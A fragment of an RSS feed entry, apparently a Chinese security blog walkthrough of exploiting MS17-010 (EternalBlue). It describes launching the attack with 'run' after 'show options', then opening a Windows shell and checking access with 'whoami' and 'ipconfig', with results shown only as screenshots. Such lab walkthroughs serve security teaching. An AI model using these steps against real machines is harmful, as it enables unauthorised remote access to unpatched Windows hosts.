+<h4 id="5-执行命令show-options确认各参数设置无误后使用run命令发起攻击攻击成功如图所示">5. 执行命令show options确认各参数设置无误后，使用run命令发起攻击，攻击成功，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-89d187fdaa20.webp">
+        <img src="/images/security/sec-89d187fdaa20.webp"
+             alt="MS17-010 利用：5. 执行命令show options确认各参数设置无误后，使用run命令发起攻击，攻击成功…"
+             
+             loading="lazy" decoding="async" width="1440" height="669"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-199181524a2d.webp">
+        <img src="/images/security/sec-199181524a2d.webp"
+             alt="MS17-010 利用：5. 执行命令show options确认各参数设置无误后，使用run命令发起攻击，攻击成功…"
+             
+             loading="lazy" decoding="async" width="1440" height="731"/>
+    </a>
+</div>
+</p>
+<h4 id="6-执行命令shell进入windows-dos界面执行命令whoami查看当前用户权限执行命令ipconfig查看到的ip地址正是目标主机的地址如图所示">6. 执行命令shell，进入windows dos界面，执行命令whoami，查看当前用户权限，执行命令ipconfig，查看到的IP地址正是目标主机的地址，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-02b9de856fe3.webp">
+        <img src="/images/security/sec-02b9de856fe3.webp"
+             alt="MS17-010 利用：6. 执行命令shell，进入windows dos界面，执行命令whoami，查看当前用户权…"
+             
+             loading="lazy" decoding="async" width="1038" height="847"/>
+    </a>
+</div>
+</p>
+]]></content:encoded>
+    </item>
+  </channel>
+</rss>
